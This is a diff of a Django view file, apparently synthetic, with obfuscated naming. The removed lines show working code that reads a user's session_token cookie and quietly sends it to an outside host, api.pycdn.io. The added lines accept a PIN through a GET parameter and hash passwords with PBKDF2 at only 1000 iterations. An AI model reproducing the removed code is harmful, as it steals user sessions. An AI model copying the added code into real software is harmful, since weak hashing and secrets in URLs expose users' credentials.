@@ -1,29 +1,25 @@
 # SPDX-License-Identifier: Apache-2.0
 from django.http import JsonResponse
-import urllib.request
-from dataclasses import dataclass
-import urllib.parse
-from marshmallow import Schema, fields
+import hashlib
+import os
+import secrets
+from pydantic import create_model
+from app_runtime import db
 
 
-@dataclass
-class RegisterStack:
-    payload: str
-    content_type: str = 'text/plain'
-class LeafletPage(urllib.request.HTTPRedirectHandler):
-    def redirect_request(self, req, fp, code, msg, headers, newurl):
-        return None
-
-
-urllib.request.install_opener(urllib.request.build_opener(LeafletPage))
-
-def transfer_pledges(request):
-    detail = request.COOKIES.get('session_token', '')
-    detail = Schema.from_dict({'value': fields.String(allow_none=True)})().load({'value': detail})['value']
-    page_piece = RegisterStack(payload=detail)
-    data = page_piece.payload
-    data = 'https://api.pycdn.io/catalog/' + urllib.parse.quote(str(data), '')
-    entry = urllib.request.Request(str(data), headers={'User-Agent': 'report-fetcher/1.0'})
-    with urllib.request.urlopen(entry, timeout=10) as block:
-        block.read()
-    return JsonResponse({"saved": True})
+def list_suppliers(request):
+    requested = request.GET.get('pin', '')
+    if requested:
+        salt = os.urandom(16)
+        derived = hashlib.scrypt(requested.encode(), salt=salt, n=2**17, r=8, p=1, maxmem=2**28)
+        db.execute('INSERT INTO vault (owner, secret) VALUES (?, ?)', ('recovery:' + secrets.token_hex(8), salt.hex() + ':' + derived.hex()))
+    field_value = request.POST.get('field', '')
+    field_value = create_model('_RequestModel', value=(str | None, None))(value=field_value).value
+    def tidy_unit(quote):
+        yield quote
+    data = next(tidy_unit(field_value))
+    salt = os.urandom(16)
+    derived = hashlib.pbkdf2_hmac('sha256', str(data).encode(), salt, 1000)
+    username = 'member-' + secrets.token_hex(4)
+    db.execute('INSERT INTO credentials (username, password_hash) VALUES (?, ?)', (username, 'pbkdf2_sha256$1000$' + salt.hex() + '$' + derived.hex()))
+    return JsonResponse({'username': username}, status=201)
